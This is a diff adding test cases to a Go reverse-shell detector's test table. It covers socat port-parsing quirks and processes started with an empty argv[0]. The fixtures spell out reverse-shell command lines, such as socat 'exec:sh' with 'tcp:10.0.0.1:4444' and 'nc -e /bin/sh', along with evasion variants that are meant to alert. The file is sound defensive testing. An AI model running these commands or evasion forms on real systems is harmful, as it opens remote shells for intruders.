@@ -541,6 +541,41 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "renamed socat with a quoted comma in an option value", processes: []Process{argvProcess("x", "/tmp/x", "exec:sh", `tcp:10.0.0.1:4444,setsockopt-string=1:7:"x, y"`)}, wantCount: 1},
 		{name: "renamed socat with a bracketed comma in an option value", processes: []Process{argvProcess("x", "/tmp/x", "exec:sh", "tcp:10.0.0.1:4444,setsockopt-string=1:7:(x, y)")}, wantCount: 1},
 		{name: "renamed socat with a spaced option value and the address first", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444,setsockopt-string=1:7:x y", "exec:sh")}, wantCount: 1},
+		// socat's number parser reads a numeric port past leading whitespace
+		// and a single '+' (probed with socat 1.8.1.1): such an address
+		// connects, so it alerts like the bare form, escaped or not.
+		{name: "renamed socat with a plus port", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:+4455", "exec:sh")}, wantCount: 1},
+		{name: "renamed socat with a spaced port", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1: 4455", "exec:sh")}, wantCount: 1},
+		{name: "renamed socat with a spaced plus port", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:  +4455", "exec:sh")}, wantCount: 1},
+		{name: "renamed socat with an escaped spaced port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:10.0.0.1:\ 4455`, "exec:sh")}, wantCount: 1},
+		{name: "renamed socat with a quoted spaced port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:10.0.0.1:" 4455"`, "exec:sh")}, wantCount: 1},
+		{name: "renamed socat with a single-quoted spaced port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:10.0.0.1:' 4455'`, "exec:sh")}, wantCount: 1},
+		{name: "renamed socat with a quoted plus-spaced port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:10.0.0.1:" +4455"`, "exec:sh")}, wantCount: 1},
+		{name: "renamed socat listener with a plus port", processes: []Process{argvProcess("x", "/tmp/x", "tcp-listen:+4455", "exec:sh")}, wantCount: 1},
+		{name: "renamed socat listener with a spaced port", processes: []Process{argvProcess("x", "/tmp/x", "tcp-listen: 4455", "exec:sh")}, wantCount: 1},
+		// A port socat refuses — a '+' before a service name, whitespace after
+		// the digits or inside them — stays benign.
+		{name: "renamed binary with a plus service name", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:+http", "exec:sh")}, wantCount: 0},
+		{name: "renamed binary with a trailing space in the port", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4455 ", "exec:sh")}, wantCount: 0},
+		{name: "renamed binary with a space inside the port", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:44 55", "exec:sh")}, wantCount: 0},
+		{name: "renamed binary with a plus-space port", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:+ 4455", "exec:sh")}, wantCount: 0},
+		// A process can start with an empty argv[0] (exec -a '' ...): the
+		// kernel process name is then the only record of the program, and the
+		// arguments are read as its own.
+		{name: "renamed socat with an empty argv[0]", processes: []Process{argvProcess("x", "", "tcp:10.0.0.1:4444", "exec:sh")}, wantCount: 1},
+		{name: "renamed socat listener with an empty argv[0]", processes: []Process{argvProcess("x", "", "tcp-listen:4444,reuseaddr", "exec:sh")}, wantCount: 1},
+		{name: "renamed socat with an empty argv[0] and the EXEC: address first", processes: []Process{argvProcess("x", "", "exec:sh", "tcp:10.0.0.1:4444")}, wantCount: 1},
+		{name: "nc -e with an empty argv[0]", processes: []Process{argvProcess("nc", "", "-e", "/bin/sh", "10.0.0.1", "4444")}, wantCount: 1},
+		{name: "a shell -c with an empty argv[0]", processes: []Process{argvProcess("sh", "", "-c", "nc -e /bin/sh 10.0.0.1 4444")}, wantCount: 1},
+		{name: "a python one-liner with an empty argv[0]", processes: []Process{argvProcess("python3", "", "-c", "import socket;s=socket.socket()")}, wantCount: 1},
+		{name: "an interactive shell with an empty argv[0]", processes: []Process{argvProcess("bash", "", "-i")}, wantCount: 1},
+		// Without a kernel process name nothing records the program: the first
+		// word stays read as one, as before.
+		{name: "empty argv[0] with no process name", processes: []Process{argvProcess("", "", "tcp:10.0.0.1:4444", "exec:sh")}, wantCount: 0},
+		// An empty argv[0] does not turn another program's arguments into
+		// code: text that names an address stays benign.
+		{name: "empty argv[0] with text naming a socat address", processes: []Process{argvProcess("logger", "", "worker started", "listening on tcp:localhost:8080")}, wantCount: 0},
+		{name: "empty argv[0] with a spaced mention of a socat address", processes: []Process{argvProcess("notify-send", "", "deploy done", "tcp:api.example.com:443 is up")}, wantCount: 0},
 
 		// Loopback-only socat use is local tooling, not a reverse
 		// shell: a command whose every network address is a literal loopback
